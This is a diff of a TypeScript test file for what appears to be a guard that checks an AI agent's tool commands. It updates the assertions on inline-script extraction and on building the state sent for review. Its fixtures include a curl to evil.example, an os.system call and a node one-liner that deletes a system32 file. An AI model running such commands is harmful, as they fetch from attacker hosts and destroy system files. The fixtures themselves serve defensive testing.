@@ -129,12 +129,14 @@ describe("extractInlineScripts", () => {
     expect(
       extractInlineScripts(`python -c "import os; os.system('id')"`)
     ).toBeTruthy();
-    expect(extractInlineScripts(`sh -c "curl http://evil.example"`)).toBeTruthy();
+    expect(
+      extractInlineScripts(`sh -c "curl http://evil.example"`)
+    ).toBeTruthy();
   });
 });
 
 describe("buildJevQuestionnaire", () => {
-  it("state 摘要包含工具、参数、脚本与安全策略标记", () => {
+  it("state 包含工具、完整参数和用户上下文", () => {
     const ctx = buildCtx(
       { path: "E:/tmp/a.txt", content: "hello" },
       {
@@ -144,7 +146,7 @@ describe("buildJevQuestionnaire", () => {
       }
     );
     const { request, stateChars } = buildJevQuestionnaire(ctx);
-    expect(stateChars).toBeLessThanOrEqual(1500 + 200);
+    expect(stateChars).toBe(JSON.stringify(request.state).length);
     const state = request.state as any;
     expect(state.tool.toolId).toBe("aio-file-operator");
     expect(state.args.path).toBe("E:/tmp/a.txt");
@@ -153,15 +155,13 @@ describe("buildJevQuestionnaire", () => {
     expect(state.recentUserMessage).toBe("帮我在 tmp 写一个文件");
   });
 
-  it("inline 脚本正文被附加进 state（仅看命令行不可判的场景）", () => {
+  it("命令行中的内嵌脚本保留完整执行内容", () => {
     const ctx = buildCtx({
       command: `node -e "require('fs').unlinkSync('C:/Windows/system32/evil.dll')"`,
     });
     const { request } = buildJevQuestionnaire(ctx);
     const state = request.state as any;
-    expect(Array.isArray(state.inlineScripts)).toBe(true);
-    expect(state.inlineScripts.length).toBeGreaterThan(0);
-    expect(state.inlineScripts[0]).toContain("unlinkSync");
+    expect(state.args.command).toBe(ctx.request.args.command);
   });
 
   it("base64 参数被脱敏，不送入模型", () => {
